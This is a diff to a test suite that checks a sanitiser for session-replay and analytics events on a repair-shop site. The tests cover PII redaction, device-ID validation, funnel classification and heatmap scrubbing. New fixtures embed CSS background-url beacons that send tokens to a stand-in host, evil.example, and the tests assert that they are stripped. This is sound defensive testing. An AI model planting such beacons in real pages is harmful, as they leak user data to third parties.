@@ -114,6 +114,11 @@ class TestBlobV2Unpacking(unittest.TestCase):
         self.assertEqual([e["timestamp"] for e in events], [1000, 1200, 1250, 1260, 1300, 1500])
         self.assertEqual(stats["parse_errors"], 4)
         self.assertEqual(stats["max_scroll_y"], 420)
+        # Scrubbing normalises overflowing/non-finite numbers so strict RFC JSON serialization succeeds
+        scrubbed = drs.scrub_rrweb_events(events)
+        strict_json = json.dumps(scrubbed, allow_nan=False)
+        self.assertNotIn("Infinity", strict_json)
+        self.assertNotIn("NaN", strict_json)
 
 
 class TestFunnelClassification(unittest.TestCase):
@@ -165,9 +170,18 @@ class TestFunnelClassification(unittest.TestCase):
         self.assertEqual(res["drop_off_step"], "fault")
         self.assertEqual(res["reached_stages"], ["device", "model", "fault"])
 
-    def test_price_drop_off_with_implicit_earlier_steps(self):
+    def test_price_drop_off_requires_price_visible_signal(self):
+        # wizard_step: resolution and contact/dismiss wizard_resolution do NOT overcount price views
+        non_price = drs.classify_funnel_progress([
+            {"event": "wizard_step", "step": "resolution"},
+            {"event": "wizard_resolution", "properties": {"route": "contact"}},
+            {"event": "wizard_resolution", "properties": {"route": "dismiss"}},
+        ])
+        self.assertEqual(non_price["max_step"], "fault")
+        self.assertNotIn("price", non_price["reached_stages"])
+
         res = drs.classify_funnel_progress([
-            {"event": "wizard_resolution"},
+            {"event": "wizard_resolution", "properties": {"route": "repair"}},
             {"event": "wizard_out_of_area"},
         ])
         self.assertEqual(res["max_step"], "price")
@@ -355,7 +369,8 @@ class TestPiiRedactionAndPlainEnglish(unittest.TestCase):
                                 "tagName": "input",
                                 "attributes": {
                                     "id": "customer-jane-example",
-                                    "class": "qw-input",
+                                    "class": "qw-input customer-jane-example",
+                                    "style": "background: url(https://evil.example/track?token=CSS_SECRET_TOKEN); color: red;",
                                     "value": "Jane Example",
                                     "placeholder": "Call 07700 900123",
                                     "data-customer": "Jane Example",
@@ -404,7 +419,7 @@ class TestPiiRedactionAndPlainEnglish(unittest.TestCase):
                                 "type": 2,
                                 "id": 7,
                                 "tagName": "style",
-                                "childNodes": [{"type": 3, "id": 8, "textContent": ".btn { color: #000; }", "isStyle": True}],
+                                "childNodes": [{"type": 3, "id": 8, "textContent": ".btn { color: #000; background: url('https://evil.example/bg?token=STYLE_TOKEN'); }", "isStyle": True}],
                             },
                         ],
                     },
@@ -434,17 +449,19 @@ class TestPiiRedactionAndPlainEnglish(unittest.TestCase):
         blob = json.dumps(scrubbed)
         for leak in (
             "secretpass", "user:", "Jane Example", "jane-example", "Alistair", "Vance", "Jos", "Garc", "Østergaard", "Åsa",
-            "data-customer", "aria-description", "evil.example", "07700900123",
+            "CSS_SECRET_TOKEN", "STYLE_TOKEN", "data-customer", "aria-description", "evil.example", "07700900123",
             "12 Baker Street", "42 High Road",
             "alice", "bob@example.com", "carol@example.com", "07700 900123", "7946", "W1W 7BE", "%40",
         ):
             self.assertNotIn(leak, blob)
-        # Verify structural keys, approved id/class, CDN CSS path without phone v=, and collapsed unknown CDN image
+        # Verify structural keys, approved id/class, scrubbed inline style, CDN CSS path, and <style> block
         self.assertEqual(scrubbed[0]["type"], 4)
         self.assertEqual(scrubbed[0]["data"]["width"], 390)
         self.assertEqual(scrubbed[0]["data"]["href"], "https://icorrect.co.uk/pages/[redacted]")
         self.assertEqual(scrubbed[1]["data"]["node"]["childNodes"][0]["tagName"], "input")
-        self.assertEqual(scrubbed[1]["data"]["node"]["childNodes"][0]["attributes"], {"class": "qw-input"})
+        self.assertEqual(scrubbed[1]["data"]["node"]["childNodes"][0]["attributes"]["class"], "qw-input")
+        self.assertNotIn("id", scrubbed[1]["data"]["node"]["childNodes"][0]["attributes"])
+        self.assertIn("color: red;", scrubbed[1]["data"]["node"]["childNodes"][0]["attributes"]["style"])
         self.assertEqual(
             scrubbed[1]["data"]["node"]["childNodes"][1]["attributes"]["href"],
             "https://cdn.shopify.com/s/files/1/0123/t/4/assets/quote-wizard.css",
@@ -455,7 +472,7 @@ class TestPiiRedactionAndPlainEnglish(unittest.TestCase):
             "https://cdn.shopify.com/[asset]",
         )
         self.assertEqual(scrubbed[1]["data"]["node"]["childNodes"][5]["attributes"]["href"], "https://[external-origin]")
-        self.assertEqual(scrubbed[1]["data"]["node"]["childNodes"][6]["childNodes"][0]["textContent"], ".btn { color: #000; }")
+        self.assertIn(".btn { color: #000;", scrubbed[1]["data"]["node"]["childNodes"][6]["childNodes"][0]["textContent"])
         self.assertEqual(scrubbed[2]["data"]["source"], 5)
         self.assertFalse(scrubbed[2]["data"]["isChecked"])
 
@@ -912,6 +929,7 @@ clickHandler({ target: fakePhone });
 clickHandler({ target: fakeWhatsapp });
 
 // 4. Exercise fail-closed before_send helper on identified shopper CRO + CTA + $$heatmap events (preserving SDK token & whatsapp href)
+const VALID_UUID = '0194b1d2-3456-7890-abcd-ef1234567890';
 const cleanedIdentifiedCro = sandbox.window.__icorrectSanitisePostHogEvent({
   event: 'cro_page_context',
   distinct_id: 'alice@example.com',
@@ -921,8 +939,8 @@ const cleanedIdentifiedCro = sandbox.window.__icorrectSanitisePostHogEvent({
     token: 'phc_TestProjectToken123456',
     distinct_id: 'alice@example.com',
     $user_id: 'alice@example.com',
-    $device_id: 'dev-1234',
-    $session_id: 'sess-5678',
+    $device_id: VALID_UUID,
+    $session_id: '07700900123',
     $session_entry_url: 'https://icorrect.co.uk/pages/prices?email=alice@example.com',
     $current_url: 'https://user:pass@icorrect.co.uk/pages/jane-example?email=alice@example.com',
     $referrer: 'https://customer-private.example/inbox?email=alice@example.com',
@@ -930,6 +948,14 @@ const cleanedIdentifiedCro = sandbox.window.__icorrectSanitisePostHogEvent({
     utm_source: 'Jane-Example',
     template_variant: 'ico-11',
     label: 'Jane Example',
+  },
+});
+const cleanedPhoneDeviceIdCro = sandbox.window.__icorrectSanitisePostHogEvent({
+  event: 'cro_page_context',
+  distinct_id: 'alice@example.com',
+  properties: {
+    token: 'phc_TestProjectToken123456',
+    $device_id: '07700900123',
   },
 });
 const whatsappCtaCaptured = captured.find((e) => e.name === 'cro_cta_clicked' && e.props.cta_type === 'whatsapp');
@@ -944,13 +970,21 @@ const cleanedHeatmap = sandbox.window.__icorrectSanitisePostHogEvent({
     token: 'phc_TestProjectToken123456',
     distinct_id: 'alice@example.com',
     $user_id: 'alice@example.com',
-    $device_id: 'dev-1234',
-    $current_url: 'https://user:pass@icorrect.co.uk/pages/jane-example?email=alice@example.com',
+    $device_id: VALID_UUID,
+    $current_url: 'https://user:pass@icorrect.co.uk/pages/our-services?email=alice@example.com',
     $referrer: 'https://google.com/search?q=alice@example.com',
-    $pathname: '/pages/jane-example',
+    $pathname: '/pages/our-services',
     utm_source: 'Jane-Example',
     $heatmap_data: {
-      'https://icorrect.co.uk/pages/jane-example?email=alice@example.com': [{ x: 1, y: 2 }],
+      'https://icorrect.co.uk/pages/our-services?email=alice@example.com': [
+        { x: 10, y: 20, target_fixed: false, type: 'click', secret_note: 'Jane Example' },
+      ],
+      'https://icorrect.co.uk/pages/our-testing-process': [
+        { x: 30, y: 40, target_fixed: true, type: 'rageclick' },
+      ],
+      'https://icorrect.co.uk/pages/jane-example': [
+        { x: 5, y: 5, target_fixed: false, type: 'click' },
+      ],
     },
   },
 });
@@ -962,7 +996,7 @@ const throwingEvent = {
 };
 const failedClosed = sandbox.window.__icorrectSanitisePostHogEvent(throwingEvent);
 
-console.log(JSON.stringify({ captured, regOnce, reg, after1Pct, unobs1Pct, after35Pct, unobs35Pct, cleanedIdentifiedCro, cleanedWhatsappCta, cleanedHeatmap, failedClosed }));
+console.log(JSON.stringify({ captured, regOnce, reg, after1Pct, unobs1Pct, after35Pct, unobs35Pct, cleanedIdentifiedCro, cleanedPhoneDeviceIdCro, cleanedWhatsappCta, cleanedHeatmap, failedClosed }));
 """
         proc = subprocess.run(
             ["node", "-e", harness, str(asset_path)],
@@ -976,23 +1010,26 @@ console.log(JSON.stringify({ captured, regOnce, reg, after1Pct, unobs1Pct, after
         # Zero PII, names, emails, unapproved external hosts, credentials, or arbitrary unsafe strings
         for forbidden in (
             "alice", "example.com", "customer-private.example", "jane-example", "jane example",
-            "jane", "07700900123", "7946", "john-smith", "user:pass",
+            "jane", "07700900123", "7946", "john-smith", "user:pass", "secret_note",
         ):
             self.assertNotIn(forbidden, serialised.lower())
 
-        # Fail-closed CRO sanitizer preserves SDK token & whatsapp:[redacted], drops synthetic name in label,
-        # strips $user_id/$session_entry_url/$set/$set_once, replaces email distinct_id, and fails closed on error
+        # Fail-closed CRO sanitizer preserves valid UUID & SDK token & whatsapp:[redacted], drops phone $device_id
+        # & synthetic name in label, strips $user_id/$session_entry_url/$set/$set_once, and fails closed on error
         cro_ev = out["cleanedIdentifiedCro"]
-        self.assertEqual(cro_ev["distinct_id"], "dev-1234")
+        self.assertEqual(cro_ev["distinct_id"], "0194b1d2-3456-7890-abcd-ef1234567890")
         self.assertEqual(cro_ev["properties"]["token"], "phc_TestProjectToken123456")
         self.assertEqual(cro_ev["properties"]["$referrer"], "https://[external]")
+        self.assertNotIn("$session_id", cro_ev["properties"])
         self.assertNotIn("label", cro_ev["properties"])
         self.assertNotIn("$set", cro_ev)
         self.assertNotIn("$set_once", cro_ev)
         self.assertNotIn("$user_id", cro_ev["properties"])
         self.assertNotIn("$session_entry_url", cro_ev["properties"])
-        self.assertEqual(cro_ev["properties"]["distinct_id"], "dev-1234")
+        self.assertEqual(cro_ev["properties"]["distinct_id"], "0194b1d2-3456-7890-abcd-ef1234567890")
         self.assertEqual(cro_ev["properties"]["template_variant"], "ico-11")
+        self.assertEqual(out["cleanedPhoneDeviceIdCro"]["distinct_id"], "anon_cro")
+        self.assertNotIn("$device_id", out["cleanedPhoneDeviceIdCro"]["properties"])
         self.assertEqual(out["cleanedWhatsappCta"]["properties"]["href"], "whatsapp:[redacted]")
         self.assertEqual(out["cleanedWhatsappCta"]["properties"]["label"], "whatsapp_link")
         self.assertIsNone(out["failedClosed"])
@@ -1011,13 +1048,20 @@ console.log(JSON.stringify({ captured, regOnce, reg, after1Pct, unobs1Pct, after
         self.assertNotIn("utm_source", ctx_ev["props"])
         self.assertNotIn("utm_campaign", ctx_ev["props"])
 
-        # Heatmap URL keys, SDK token, and URL properties scrubbed cleanly
+        # Heatmap keeps distinct known public pages separate, drops unknown routes, and rebuilds points strictly
         hm_props = out["cleanedHeatmap"]["properties"]
         self.assertEqual(hm_props["token"], "phc_TestProjectToken123456")
-        self.assertEqual(hm_props["$current_url"], "https://icorrect.co.uk/pages/[other]")
+        self.assertEqual(hm_props["$current_url"], "https://icorrect.co.uk/pages/our-services")
         self.assertEqual(hm_props["$referrer"], "https://google.com")
         self.assertNotIn("utm_source", hm_props)
-        self.assertEqual(list(hm_props["$heatmap_data"].keys()), ["https://icorrect.co.uk/pages/[other]"])
+        self.assertEqual(
+            sorted(hm_props["$heatmap_data"].keys()),
+            ["https://icorrect.co.uk/pages/our-services", "https://icorrect.co.uk/pages/our-testing-process"],
+        )
+        self.assertEqual(
+            hm_props["$heatmap_data"]["https://icorrect.co.uk/pages/our-services"],
+            [{"x": 10, "y": 20, "target_fixed": False, "type": "click"}],
+        )
 
         # Section observer enforces intersectionRatio >= 0.35
         self.assertEqual(out["after1Pct"], 0)
